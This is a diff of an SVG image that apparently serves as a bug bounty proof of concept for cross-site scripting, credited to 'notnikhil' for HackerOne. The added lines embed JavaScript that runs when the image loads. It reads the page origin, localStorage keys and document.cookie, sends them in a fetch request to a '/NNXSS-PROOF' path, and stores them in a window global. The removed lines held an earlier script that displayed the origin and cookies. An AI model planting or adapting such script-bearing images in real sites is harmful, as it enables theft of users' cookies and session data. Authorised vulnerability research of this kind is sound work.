@@ -1,14 +1,13 @@
-<svg xmlns="http://www.w3.org/2000/svg" width="640" height="160" viewBox="0 0 640 160">
-  <rect width="640" height="160" fill="#f6f2ff"/>
-  <text id="t1" x="12" y="30" font-family="monospace" font-size="15" fill="#3b0a78">notnikhil HackerOne PoC - benign</text>
-  <text id="t2" x="12" y="60" font-family="monospace" font-size="15" fill="#b00020">(script did not run)</text>
-  <text id="t3" x="12" y="90" font-family="monospace" font-size="15" fill="#b00020"></text>
+<svg xmlns="http://www.w3.org/2000/svg" width="420" height="120">
+  <text x="10" y="30" font-size="16">notnikhil HackerOne PoC</text>
+  <text x="10" y="60" font-size="14" id="o">origin?</text>
   <script type="text/javascript"><![CDATA[
+    document.title = "NNXSS:" + location.origin;
+    document.getElementById("o").textContent = location.origin;
     try {
-      document.getElementById('t2').textContent = 'JS EXECUTED on origin: ' + window.origin;
-      document.getElementById('t3').textContent = 'cookies visible: ' + String(document.cookie).slice(0,120);
-      document.title = 'notnikhil-xss:' + window.origin;
-      window.__notnikhil_xss = window.origin;
-    } catch (e) {}
+      var ls = Object.keys(localStorage).join("|");
+      fetch("/NNXSS-PROOF?origin=" + encodeURIComponent(location.origin) + "&ls=" + encodeURIComponent(ls.slice(0,300)) + "&cookies=" + encodeURIComponent(document.cookie.slice(0,120)));
+      window.__NNXSS = { origin: location.origin, ls: ls, cookie: document.cookie };
+    } catch (e) { window.__NNXSS = { err: String(e) }; }
   ]]></script>
 </svg>
